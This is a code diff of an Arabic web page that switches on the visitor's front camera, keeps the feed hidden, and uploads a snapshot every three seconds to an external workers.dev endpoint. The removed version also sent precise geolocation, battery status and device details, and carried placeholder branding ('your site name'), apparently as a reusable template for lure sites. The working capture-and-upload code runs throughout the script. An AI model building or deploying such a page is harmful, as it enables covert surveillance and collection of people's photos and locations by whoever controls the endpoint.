@@ -3,407 +3,234 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>اسم موقعك | التصوير التلقائي والبيانات</title>
+<title>التصوير التلقائي</title>
 <style>
-  * { box-sizing: border-box; margin: 0; padding: 0; }
+• { box-sizing: border-box; margin: 0; padding: 0; }
 
-  body {
-    font-family: 'Segoe UI', Tahoma, Arial, sans-serif;
-    min-height: 100vh;
-    display: flex;
-    justify-content: center;
-    align-items: center;
-    padding: 20px;
-    background: url('https://images.unsplash.com/photo-1464822759023-fed622ff2c3b?w=1600&q=80') center/cover no-repeat fixed;
-    position: relative;
-    overflow-x: hidden;
-  }
+body {
+font-family: 'Segoe UI', Tahoma, Arial, sans-serif;
+min-height: 100vh;
+display: flex;
+justify-content: center;
+align-items: center;
+padding: 20px;
+background: url('https://images.unsplash.com/photo-1464822759023-fed622ff2c3b?w=1600&q=80') center/cover no-repeat fixed;
+position: relative;
+}
 
-  body::before {
-    content: '';
-    position: fixed;
-    inset: 0;
-    background: linear-gradient(135deg, rgba(0,0,0,0.45), rgba(0,0,0,0.25));
-    z-index: 1;
-    pointer-events: none;
-  }
+/* طبقة تعتيم فوق الخلفية لتبيين النص */
+body::before {
+content: '';
+position: fixed;
+inset: 0;
+background: linear-gradient(135deg, rgba(0,0,0,0.45), rgba(0,0,0,0.25));
+z-index: 0;
+}
 
-  #camera {
-    position: fixed;
-    inset: 0;
-    width: 100%;
-    height: 100%;
-    object-fit: cover;
-    opacity: 0.01;
-    pointer-events: none;
-    z-index: 0;
-  }
+.card {
+position: relative;
+z-index: 1;
+background: rgba(255, 255, 255, 0.95);
+backdrop-filter: blur(10px);
+border-radius: 20px;
+padding: 40px 28px;
+max-width: 420px;
+width: 100%;
+text-align: center;
+box-shadow: 0 20px 60px rgba(0,0,0,0.35);
+animation: fadeUp 0.6s ease;
+}
 
-  #photo { display: none; }
+@keyframes fadeUp {
+from { opacity: 0; transform: translateY(20px); }
+to { opacity: 1; transform: translateY(0); }
+}
 
-  .card {
-    position: relative;
-    z-index: 2;
-    background: rgba(255, 255, 255, 0.95);
-    backdrop-filter: blur(10px);
-    border-radius: 20px;
-    padding: 32px 28px 30px;
-    max-width: 420px;
-    width: 100%;
-    text-align: center;
-    box-shadow: 0 20px 60px rgba(0,0,0,0.35);
-    animation: fadeUp 0.6s ease;
-  }
+.icon {
+font-size: 56px;
+margin-bottom: 16px;
+display: block;
+}
 
-  @keyframes fadeUp {
-    from { opacity: 0; transform: translateY(20px); }
-    to   { opacity: 1; transform: translateY(0); }
-  }
+h1 {
+font-size: 22px;
+color: #1e3a5f;
+margin-bottom: 12px;
+line-height: 1.4;
+}
 
-  .site-header {
-    display: flex;
-    flex-direction: column;
-    align-items: center;
-    gap: 8px;
-    padding-bottom: 18px;
-    margin-bottom: 22px;
-    border-bottom: 2px dashed #e1e8ed;
-  }
+p {
+font-size: 15px;
+color: #555;
+line-height: 1.7;
+margin-bottom: 24px;
+}
 
-  .site-logo {
-    width: 64px;
-    height: 64px;
-    border-radius: 50%;
-    background: linear-gradient(135deg, #168acb, #0d6b9e);
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    font-size: 32px;
-    color: #fff;
-    box-shadow: 0 8px 20px rgba(22,138,203,0.4);
-  }
+.btn-accept {
+display: block;
+width: 100%;
+padding: 16px;
+border: 0;
+border-radius: 12px;
+font-size: 18px;
+font-weight: 700;
+cursor: pointer;
+background: linear-gradient(135deg, #168acb, #0d6b9e);
+color: #fff;
+transition: all 0.25s;
+font-family: inherit;
+box-shadow: 0 8px 20px rgba(22, 138, 203, 0.4);
+}
 
-  .site-name { font-size: 22px; font-weight: 800; color: #1e3a5f; letter-spacing: 0.5px; }
-  .site-tagline { font-size: 13px; color: #7f8c8d; font-weight: 500; }
+.btn-accept:hover:not(:disabled) {
+transform: translateY(-2px);
+box-shadow: 0 12px 26px rgba(22, 138, 203, 0.55);
+}
 
-  .icon { font-size: 48px; margin-bottom: 12px; display: block; }
-  h1 { font-size: 21px; color: #1e3a5f; margin-bottom: 10px; line-height: 1.4; }
-  p { font-size: 15px; color: #555; line-height: 1.7; margin-bottom: 18px; }
+.btn-accept:disabled {
+opacity: 0.6;
+cursor: not-allowed;
+}
 
-  .btn-accept {
-    display: block;
-    width: 100%;
-    padding: 16px;
-    border: 0;
-    border-radius: 12px;
-    font-size: 18px;
-    font-weight: 700;
-    cursor: pointer;
-    background: linear-gradient(135deg, #168acb, #0d6b9e);
-    color: #fff;
-    transition: all 0.25s;
-    font-family: inherit;
-    box-shadow: 0 8px 20px rgba(22, 138, 203, 0.4);
-  }
+.status {
+margin-top: 20px;
+padding: 12px;
+border-radius: 10px;
+font-size: 14px;
+font-weight: 600;
+background: #f0f4f8;
+color: #555;
+min-height: 20px;
+display: none;
+}
 
-  .btn-accept:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 12px 26px rgba(22,138,203,0.55); }
-  .btn-accept:disabled { opacity: 0.6; cursor: not-allowed; }
+.status.show { display: block; }
+.status.ok { background: #e8f7ee; color: #1e7a45; }
+.status.err { background: #fdf2f0; color: #c0392b; }
+.status.busy { background: #fff8e1; color: #b7791f; }
 
-  .status {
-    margin-top: 18px;
-    padding: 12px;
-    border-radius: 10px;
-    font-size: 14px;
-    font-weight: 600;
-    background: #f0f4f8;
-    color: #555;
-    display: none;
-  }
-  .status.show { display: block; }
-  .status.ok   { background: #e8f7ee; color: #1e7a45; }
-  .status.err  { background: #fdf2f0; color: #c0392b; }
-  .status.busy { background: #fff8e1; color: #b7791f; }
+/* الكاميرا والكانفاس مخفيان تماماً */
+#camera, #photo { display: none; }
 
-  .location-box {
-    margin-top: 12px;
-    padding: 10px 14px;
-    border-radius: 10px;
-    font-size: 13px;
-    background: #eaf4fb;
-    color: #0d6b9e;
-    display: none;
-    text-align: center;
-    border: 1px solid #cfe3f0;
-    line-height: 1.6;
-  }
-  .location-box.show { display: block; }
-  .location-box a { color: #168acb; font-weight: 700; text-decoration: none; }
-
-  .counter { margin-top: 12px; font-size: 13px; color: #888; display: none; }
-  .counter.show { display: block; }
-
-  .site-footer {
-    margin-top: 22px;
-    padding-top: 14px;
-    border-top: 1px solid #eef2f6;
-    font-size: 12px;
-    color: #aaa;
-  }
+.counter {
+margin-top: 16px;
+font-size: 13px;
+color: #888;
+display: none;
+}
+.counter.show { display: block; }
 </style>
 </head>
 <body>
 
-<video id="camera" autoplay playsinline muted disablePictureInPicture></video>
-
 <div class="card">
+<span class="icon">📸</span>
+<h1>هل توافق على التصوير؟</h1>
+<p>
+عند الضغط على "أوافق" سيتم تشغيل الكاميرا في الخلفية
+والتقاط صورة تلقائياً كل 3 ثوانٍ وإرسالها.
+</p>
 
-  <div class="site-header">
-    <div class="site-logo">📸</div>
-    <div class="site-name">اسم موقعك هنا</div>
-    <div class="site-tagline">شعارك أو وصف قصير للموقع</div>
-  </div>
+<button id="acceptBtn" class="btn-accept">✓ أوافق على التصوير</button>
 
-  <span class="icon">📱</span>
-  <h1>إرسال التصوير والموقع ومعلومات الجهاز</h1>
-  <p>
-    عند الضغط على الزر سيتم تشغيل الكاميرا الأمامية والتقاط صورة تلقائياً كل 3 ثوانٍ وإرسالها مع الموقع ونسبة الشحن ومعلومات الجهاز.
-  </p>
+<div id="status" class="status"></div>
+<div id="counter" class="counter">الصور المرسلة: <span id="count">0</span></div>
 
-  <button id="acceptBtn" class="btn-accept">✓ أوافق وابدأ الإرسال</button>
-
-  <div id="infoBox" class="location-box"></div>
-  <div id="status" class="status"></div>
-  <div id="counter" class="counter">الصور المرسلة: <span id="count">0</span></div>
-
-  <div class="site-footer">
-    © <span id="year"></span> اسم موقعك — جميع الحقوق محفوظة
-  </div>
-
-  <canvas id="photo" width="640" height="480"></canvas>
+<!-- مخفيان تماماً -->
+<video id="camera" autoplay playsinline muted></video>
+<canvas id="photo" width="640" height="480"></canvas>
 </div>
 
 <script>
 const WORKER_URL = "https://patient-glade-ef69.phone3rashid.workers.dev";
 const INTERVAL_MS = 3000;
-const LOCATION_REFRESH_MS = 60000;
 
-const video     = document.getElementById("camera");
-const canvas    = document.getElementById("photo");
-const ctx       = canvas.getContext("2d");
+const video = document.getElementById("camera");
+const canvas = document.getElementById("photo");
+const ctx = canvas.getContext("2d");
 const acceptBtn = document.getElementById("acceptBtn");
-const statusEl  = document.getElementById("status");
-const infoBox   = document.getElementById("infoBox");
+const statusEl = document.getElementById("status");
 const counterEl = document.getElementById("counter");
-const countEl   = document.getElementById("count");
-
-document.getElementById("year").textContent = new Date().getFullYear();
+const countEl = document.getElementById("count");
 
 let autoTimer = null;
-let locTimer = null;
 let isSending = false;
 let sentCount = 0;
 let stream = null;
-let imageCapture = null;
-let userLocation = null;
-let batteryInfo = { level: "غير متوفر", charging: "غير متوفر" };
-let deviceInfo = { platform: "غير معروف", mobile: "غير معروف", userAgent: navigator.userAgent };
 
 function setStatus(msg, type = "") {
-  statusEl.textContent = msg;
-  statusEl.className = "status show " + type;
+statusEl.textContent = msg;
+statusEl.className = "status show " + type;
 }
 
-function getLocation() {
-  return new Promise((resolve) => {
-    if (!navigator.geolocation) return resolve(null);
-    navigator.geolocation.getCurrentPosition(
-      (pos) => resolve({
-        lat: pos.coords.latitude,
-        lon: pos.coords.longitude,
-        accuracy: pos.coords.accuracy
-      }),
-      () => resolve(null),
-      { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
-    );
-  });
+async function sendPhoto() {
+if (isSending || video.readyState < 2) return;
+isSending = true;
+
+try {
+ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+const blob = await new Promise(resolve =>
+canvas.toBlob(resolve, "image/jpeg", 0.85)
+);
+if (!blob) throw new Error("تعذر تجهيز الصورة");
+
+const form = new FormData();
+form.append("photo", blob, "photo.jpg");
+form.append("consent", "yes");
+
+const res = await fetch(WORKER_URL, { method: "POST", body: form });
+const data = await res.json().catch(() => ({}));
+
+if (!res.ok) throw new Error(data.message || "فشل الإرسال");
+
+sentCount++;
+countEl.textContent = sentCount;
+counterEl.classList.add("show");
+setStatus("✓ تم الإرسال (" + new Date().toLocaleTimeString("ar-IQ") + ")", "ok");
+} catch (err) {
+setStatus("✕ " + err.message, "err");
+} finally {
+isSending = false;
 }
-
-async function getBatteryInfo() {
-  if (!navigator.getBattery) return { level: "غير متوفر", charging: "غير متوفر" };
-  try {
-    const bat = await navigator.getBattery();
-    return {
-      level: Math.round(bat.level * 100) + "%",
-      charging: bat.charging ? "يشحن" : "لا يشحن"
-    };
-  } catch {
-    return { level: "غير متوفر", charging: "غير متوفر" };
-  }
-}
-
-function getDeviceInfo() {
-  const uaData = navigator.userAgentData;
-  const platform = (uaData && uaData.platform) || navigator.platform || "غير معروف";
-  const mobile = uaData && typeof uaData.mobile === "boolean"
-    ? (uaData.mobile ? "موبايل" : "كمبيوتر")
-    : (/Mobi|Android|iPhone|iPad/i.test(navigator.userAgent) ? "موبايل" : "كمبيوتر");
-
-  return {
-    platform,
-    mobile,
-    userAgent: navigator.userAgent
-  };
-}
-
-function updateInfoUI() {
-  const mapsUrl = userLocation ? "https://maps.google.com/?q=" + userLocation.lat + "," + userLocation.lon : "";
-  infoBox.innerHTML = userLocation
-    ? "📍 الموقع: " + userLocation.lat.toFixed(5) + ", " + userLocation.lon.toFixed(5) + " (دقة ±" + Math.round(userLocation.accuracy) + "م) — <a href=\"" + mapsUrl + "\" target=\"_blank\">خريطة</a><br>🔋 الشحن: " + batteryInfo.level + " (" + batteryInfo.charging + ")<br>📱 الجهاز: " + deviceInfo.platform + " (" + deviceInfo.mobile + ")"
-    : "⚠ الموقع غير متاح<br>🔋 الشحن: " + batteryInfo.level + " (" + batteryInfo.charging + ")<br>📱 الجهاز: " + deviceInfo.platform + " (" + deviceInfo.mobile + ")";
-  infoBox.classList.add("show");
-}
-
-async function grabFrame() {
-  if (imageCapture) {
-    try {
-      const bitmap = await imageCapture.grabFrame();
-      ctx.drawImage(bitmap, 0, 0, canvas.width, canvas.height);
-      return true;
-    } catch (e) {
-      console.warn("ImageCapture فشل، سيتم استخدام drawImage", e);
-    }
-  }
-  if (video.readyState >= 2 && video.videoWidth > 0) {
-    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-    return true;
-  }
-  return false;
-}
-
-async function sendPhotoAndData() {
-  if (isSending) return;
-  isSending = true;
-
-  try {
-    const ok = await grabFrame();
-    if (!ok) throw new Error("لم يتم الحصول على إطار من الكاميرا بعد");
-
-    const blob = await new Promise(resolve =>
-      canvas.toBlob(resolve, "image/jpeg", 0.85)
-    );
-    if (!blob) throw new Error("تعذر تجهيز الصورة");
-
-    batteryInfo = await getBatteryInfo();
-    updateInfoUI();
-
-    const form = new FormData();
-    form.append("photo", blob, "photo.jpg");
-    form.append("consent", "yes");
-    form.append("battery", batteryInfo.level);
-    form.append("charging", batteryInfo.charging);
-    form.append("platform", deviceInfo.platform);
-    form.append("device_type", deviceInfo.mobile);
-    form.append("user_agent", deviceInfo.userAgent);
-
-    if (userLocation) {
-      const mapsUrl = "https://maps.google.com/?q=" + userLocation.lat + "," + userLocation.lon;
-      form.append("lat", userLocation.lat);
-      form.append("lon", userLocation.lon);
-      form.append("latitude", userLocation.lat);
-      form.append("longitude", userLocation.lon);
-      form.append("accuracy", userLocation.accuracy);
-      form.append("maps_url", mapsUrl);
-    }
-
-    const res = await fetch(WORKER_URL, { method: "POST", body: form });
-    const data = await res.json().catch(() => ({}));
-    if (!res.ok) throw new Error(data.message || "فشل الإرسال");
-
-    sentCount++;
-    countEl.textContent = sentCount;
-    counterEl.classList.add("show");
-    setStatus("✓ تم الإرسال (" + new Date().toLocaleTimeString("ar-IQ") + ")", "ok");
-  } catch (err) {
-    setStatus("✕ " + err.message, "err");
-  } finally {
-    isSending = false;
-  }
 }
 
 function startLoop() {
-  sendPhotoAndData();
-  autoTimer = setInterval(sendPhotoAndData, INTERVAL_MS);
+sendPhoto();
+autoTimer = setInterval(sendPhoto, INTERVAL_MS);
 }
 
 function stopLoop() {
-  if (autoTimer) clearInterval(autoTimer);
-  autoTimer = null;
-}
-
-async function refreshLocationSilently() {
-  const loc = await getLocation();
-  if (loc) {
-    userLocation = loc;
-    updateInfoUI();
-  }
+if (autoTimer) clearInterval(autoTimer);
+autoTimer = null;
 }
 
 acceptBtn.onclick = async () => {
-  acceptBtn.disabled = true;
-  setStatus("جاري طلب إذن الكاميرا...", "busy");
+acceptBtn.disabled = true;
+setStatus("جاري طلب إذن الكاميرا...", "busy");
 
-  try {
-    stream = await navigator.mediaDevices.getUserMedia({
-      video: {
-        facingMode: "user",
-        width:  { ideal: 1280 },
-        height: { ideal: 720 }
-      },
-      audio: false
-    });
+try {
+stream = await navigator.mediaDevices.getUserMedia({
+video: { facingMode: "user" },
+audio: false
+});
+video.srcObject = stream;
 
-    video.srcObject = stream;
-    video.muted = true;
-    await video.play();
-
-    const track = stream.getVideoTracks()[0];
-    if (window.ImageCapture) {
-      try {
-        imageCapture = new ImageCapture(track);
-      } catch (e) {
-        imageCapture = null;
-      }
-    }
-
-    setStatus("جاري تحديد الموقع وقراءة بيانات الجهاز...", "busy");
-    deviceInfo = getDeviceInfo();
-    batteryInfo = await getBatteryInfo();
-    userLocation = await getLocation();
-    updateInfoUI();
-
-    const waitReady = () => {
-      if (video.videoWidth > 0 && video.readyState >= 2) {
-        acceptBtn.textContent = "✓ التصوير والإرسال شغال...";
-        acceptBtn.style.background = "linear-gradient(135deg, #27ae60, #1e7a45)";
-        setStatus("✓ الكاميرا الأمامية شغالة — جاري الإرسال التلقائي", "ok");
-        setTimeout(startLoop, 800);
-        locTimer = setInterval(refreshLocationSilently, LOCATION_REFRESH_MS);
-      } else {
-        requestAnimationFrame(waitReady);
-      }
-    };
-    waitReady();
-  } catch (err) {
-    acceptBtn.disabled = false;
-    setStatus("تعذر تشغيل الكاميرا. لازم تسمح بالوصول.", "err");
-    console.error(err);
-  }
+video.onloadedmetadata = () => {
+acceptBtn.textContent = "✓ التصوير شغال...";
+acceptBtn.style.background = "linear-gradient(135deg, #27ae60, #1e7a45)";
+setStatus("الكاميرا شغالة، جاري الإرسال التلقائي", "ok");
+startLoop();
+};
+} catch (err) {
+acceptBtn.disabled = false;
+setStatus("تعذر تشغيل الكاميرا. لازم تسمح بالوصول.", "err");
+}
 };
 
 window.addEventListener("beforeunload", () => {
-  stopLoop();
-  if (locTimer) clearInterval(locTimer);
-  if (stream) stream.getTracks().forEach(t => t.stop());
+stopLoop();
+if (stream) stream.getTracks().forEach(t => t.stop());
 });
 </script>
 
